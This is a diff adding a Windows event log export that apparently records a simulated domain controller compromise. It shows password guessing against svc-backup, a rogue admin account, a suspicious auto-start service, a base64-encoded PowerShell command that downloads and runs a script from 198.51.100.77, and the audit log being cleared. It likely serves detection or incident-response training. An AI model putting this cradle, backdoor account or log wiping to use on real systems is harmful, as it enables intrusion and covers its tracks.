@@ -1,0 +1,210 @@
+Level,Date and Time,Source,Event ID,Task Category,User,Computer,Keywords,Message
+"Information","10/02/2026 11:40:10 PM","Microsoft-Windows-Security-Auditing","4625","Logon","N/A","CORP-DC01.corp.internal","Audit Failure","An account failed to log on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Type:			3
+
+Account For Which Logon Failed:
+	Security ID:		S-1-0-0
+	Account Name:		svc-backup
+	Account Domain:		CORP
+
+Failure Information:
+	Failure Reason:		Unknown user name or bad password.
+	Status:			0xC000006D
+	Sub Status:		0xC000006A
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60124
+"
+"Information","10/02/2026 11:40:25 PM","Microsoft-Windows-Security-Auditing","4625","Logon","N/A","CORP-DC01.corp.internal","Audit Failure","An account failed to log on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Type:			3
+
+Account For Which Logon Failed:
+	Security ID:		S-1-0-0
+	Account Name:		svc-backup
+	Account Domain:		CORP
+
+Failure Information:
+	Failure Reason:		Unknown user name or bad password.
+	Status:			0xC000006D
+	Sub Status:		0xC000006A
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60128
+"
+"Information","10/02/2026 11:40:40 PM","Microsoft-Windows-Security-Auditing","4625","Logon","N/A","CORP-DC01.corp.internal","Audit Failure","An account failed to log on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Type:			3
+
+Account For Which Logon Failed:
+	Security ID:		S-1-0-0
+	Account Name:		svc-backup
+	Account Domain:		CORP
+
+Failure Information:
+	Failure Reason:		Unknown user name or bad password.
+	Status:			0xC000006D
+	Sub Status:		0xC000006A
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60132
+"
+"Information","10/02/2026 11:41:00 PM","Microsoft-Windows-Security-Auditing","4625","Logon","N/A","CORP-DC01.corp.internal","Audit Failure","An account failed to log on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Type:			3
+
+Account For Which Logon Failed:
+	Security ID:		S-1-0-0
+	Account Name:		svc-backup
+	Account Domain:		CORP
+
+Failure Information:
+	Failure Reason:		Unknown user name or bad password.
+	Status:			0xC000006D
+	Sub Status:		0xC000006A
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60136
+"
+"Information","10/02/2026 11:41:20 PM","Microsoft-Windows-Security-Auditing","4625","Logon","N/A","CORP-DC01.corp.internal","Audit Failure","An account failed to log on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Type:			3
+
+Account For Which Logon Failed:
+	Security ID:		S-1-0-0
+	Account Name:		svc-backup
+	Account Domain:		CORP
+
+Failure Information:
+	Failure Reason:		Unknown user name or bad password.
+	Status:			0xC000006D
+	Sub Status:		0xC000006A
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60140
+"
+"Information","10/02/2026 11:42:05 PM","Microsoft-Windows-Security-Auditing","4624","Logon","N/A","CORP-DC01.corp.internal","Audit Success","An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		CORP-DC01$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+New Logon:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1055
+	Account Name:		svc-backup
+	Account Domain:		CORP
+	Logon ID:		0x7A9B1C
+
+Network Information:
+	Workstation Name:	EXT-VPN-GATEWAY
+	Source Network Address:	198.51.100.77
+	Source Port:		60155
+"
+"Information","10/02/2026 11:43:10 PM","Microsoft-Windows-Security-Auditing","4720","User Account Management","N/A","CORP-DC01.corp.internal","Audit Success","A user account was created.
+
+Subject:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1055
+	Account Name:		svc-backup
+	Account Domain:		CORP
+	Logon ID:		0x7A9B1C
+
+New Account:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1188
+	Account Name:		sys-updater
+	Account Domain:		CORP
+
+Attributes:
+	SAM Account Name:	sys-updater
+	Display Name:		System Updater Service
+"
+"Information","10/02/2026 11:43:45 PM","Microsoft-Windows-Security-Auditing","4732","User Account Management","N/A","CORP-DC01.corp.internal","Audit Success","A member was added to a security-enabled local group.
+
+Subject:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1055
+	Account Name:		svc-backup
+	Account Domain:		CORP
+	Logon ID:		0x7A9B1C
+
+Target Account:
+	Security ID:		S-1-5-32-544
+	Group Name:		Administrators
+	Group Domain:		Builtin
+
+Member:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1188
+	Member Name:		sys-updater
+"
+"Information","10/02/2026 11:44:30 PM","Microsoft-Windows-System","7045","Service Control Manager","N/A","CORP-DC01.corp.internal","None","A service was installed in the system.
+
+Service Name:  WindowsHealthMonitor
+Service File Name:  C:\Users\Public\monitor.exe
+Service Type:  user mode service
+Service Start Type:  auto start
+Service Account:  LocalSystem
+"
+"Information","10/02/2026 11:45:15 PM","Microsoft-Windows-PowerShell","4104","Execute a Remote Command","CORP\svc-backup","CORP-DC01.corp.internal","None","Creating Scriptblock text (1 of 1):
+$payload = [System.Convert]::FromBase64String('SUVYKEl3ciBodHRwOi8vMTk4LjUxLjEwMC43Ny9wLnBzMSk=');
+powershell.exe -NonInteractive -ExecutionPolicy Bypass -enc $payload
+
+ScriptBlock ID: b45e0d42-8c8a-4d43-9821-4f12d8a87c12
+Path: 
+"
+"Information","10/02/2026 11:47:00 PM","Microsoft-Windows-Security-Auditing","1102","Audit Log Cleared","CORP\svc-backup","CORP-DC01.corp.internal","Audit Success","The audit log was cleared.
+Subject:
+	Security ID:		S-1-5-21-281928371-192837192-384729182-1055
+	Account Name:		svc-backup
+	Account Domain:		CORP
+	Logon ID:		0x7A9B1C
+Client:
+	Process ID:		0x15c0
+	Process Name:		C:\Windows\System32\wevtutil.exe
+"
